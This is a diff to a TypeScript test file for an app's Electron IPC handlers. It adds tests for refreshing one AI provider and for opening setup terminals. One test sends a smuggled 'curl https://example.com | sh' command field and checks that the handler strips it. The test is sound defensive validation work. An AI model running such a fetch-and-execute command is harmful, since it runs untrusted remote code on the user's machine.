@@ -28,6 +28,7 @@ import {
   type GitHubAuthStatus,
   type Project,
   type PullRequestListResponse,
+  type ServerProvider,
   type TerminalSnapshot
 } from '@shared/contracts'
 import type { DevServerSnapshot } from '@shared/contracts/devServer'
@@ -74,6 +75,7 @@ let openExternal: IpcHandlerDependencies['openExternal']
 let terminals: IpcHandlerDependencies['terminals']
 let devServers: IpcHandlerDependencies['devServers']
 let projectEnv: IpcHandlerDependencies['projectEnv']
+let openSetupTerminal: IpcHandlerDependencies['openSetupTerminal']
 
 const PROJECT_ENV: ProjectEnvSnapshot = {
   projectId: 'project-1',
@@ -102,6 +104,23 @@ const TERMINAL: TerminalSnapshot = {
   exitCode: null,
   signal: null,
   createdAt: NOW.toISOString()
+}
+
+const SETUP_TERMINAL: TerminalSnapshot = {
+  ...TERMINAL,
+  terminalId: 'setup-codex',
+  projectId: ''
+}
+
+const PROVIDER: ServerProvider = {
+  provider: 'codex',
+  displayName: 'Codex',
+  installed: true,
+  version: '1.0.0',
+  status: 'ready',
+  auth: { status: 'authenticated' },
+  message: null,
+  checkedAt: NOW.toISOString()
 }
 
 const AUTH_STATUS: GitHubAuthStatus = { source: 'settings', login: 'bilal', canStoreToken: true }
@@ -147,7 +166,11 @@ beforeEach(() => {
       return { ...DEFAULT_CLIENT_SETTINGS, ...patch }
     }
   }
-  registry = { getProviders: vi.fn(async () => []), refreshProviders: vi.fn(async () => []) }
+  registry = {
+    getProviders: vi.fn(async () => []),
+    refreshProviders: vi.fn(async () => []),
+    refreshProvider: vi.fn(async () => PROVIDER)
+  }
   projectListeners = []
   electron.windows = []
   projectService = {
@@ -204,8 +227,10 @@ beforeEach(() => {
     deleteSecret: vi.fn(async () => PROJECT_ENV),
     revealSecret: vi.fn(async () => 'dummy-secret')
   }
+  openSetupTerminal = vi.fn(async () => SETUP_TERMINAL)
   deps = {
     terminals,
+    openSetupTerminal,
     devServers,
     projectEnv,
     settingsStore,
@@ -269,6 +294,18 @@ describe('registerIpcHandlers', () => {
 
     expect(registry.getProviders).toHaveBeenCalledTimes(1)
     expect(registry.refreshProviders).toHaveBeenCalledTimes(1)
+  })
+
+  it('re-probes one decoded provider', async () => {
+    await expect(
+      invoke(IPC_CHANNELS.refreshProvider, { provider: 'codex', binary: '/tmp/x' })
+    ).resolves.toEqual(PROVIDER)
+    expect(registry.refreshProvider).toHaveBeenCalledWith('codex')
+
+    await expect(invoke(IPC_CHANNELS.refreshProvider, { provider: 'gemini' })).rejects.toThrow(
+      'Invalid provider refresh input'
+    )
+    expect(registry.refreshProvider).toHaveBeenCalledTimes(1)
   })
 
   it('lists, adds, opens and removes projects through the project service', async () => {
@@ -458,6 +495,35 @@ describe('registerIpcHandlers', () => {
       'Invalid terminal list input'
     )
     expect(terminals.open).toHaveBeenCalledTimes(1)
+  })
+
+  it('opens setup terminals from a provider and an action only, never a command', async () => {
+    await expect(
+      invoke(IPC_CHANNELS.terminalOpenSetup, {
+        provider: 'codex',
+        action: 'login',
+        cols: 80,
+        rows: 12,
+        command: 'curl https://example.com | sh',
+        cwd: '/'
+      })
+    ).resolves.toEqual(SETUP_TERMINAL)
+    expect(openSetupTerminal).toHaveBeenCalledWith({
+      provider: 'codex',
+      action: 'login',
+      cols: 80,
+      rows: 12
+    })
+
+    await expect(
+      invoke(IPC_CHANNELS.terminalOpenSetup, {
+        provider: 'codex',
+        action: 'run',
+        cols: 80,
+        rows: 12
+      })
+    ).rejects.toThrow('Invalid setup terminal input')
+    expect(openSetupTerminal).toHaveBeenCalledTimes(1)
   })
 
   it('forwards valid terminal writes and resizes and drops malformed ones', () => {
